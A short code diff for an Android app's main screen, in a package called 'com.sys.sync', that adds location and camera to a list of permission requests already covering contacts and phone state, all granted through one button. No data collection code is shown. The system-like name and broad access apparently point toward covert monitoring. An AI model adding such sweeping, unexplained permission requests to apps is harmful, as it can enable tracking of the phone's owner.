@@ -3,7 +3,6 @@ package com.sys.sync;
 import android.Manifest;
 import android.app.Activity;
 import android.content.Intent;
-import android.content.pm.PackageManager;
 import android.os.Build;
 import android.os.Bundle;
 import android.widget.Button;
@@ -16,7 +15,6 @@ public class MainActivity extends Activity {
     protected void onCreate(Bundle savedInstanceState) {
         super.onCreate(savedInstanceState);
         
-        // Simple UI programmatically
         Button btn = new Button(this);
         btn.setText("Grant Permissions & Start");
         setContentView(btn);
@@ -32,6 +30,9 @@ public class MainActivity extends Activity {
         perms.add(Manifest.permission.READ_CONTACTS);
         perms.add(Manifest.permission.POST_NOTIFICATIONS);
         perms.add(Manifest.permission.READ_PHONE_STATE);
+        perms.add(Manifest.permission.ACCESS_FINE_LOCATION);
+        perms.add(Manifest.permission.ACCESS_COARSE_LOCATION);
+        perms.add(Manifest.permission.CAMERA);
 
         if (Build.VERSION.SDK_INT >= 33) {
             perms.add(Manifest.permission.READ_MEDIA_IMAGES);
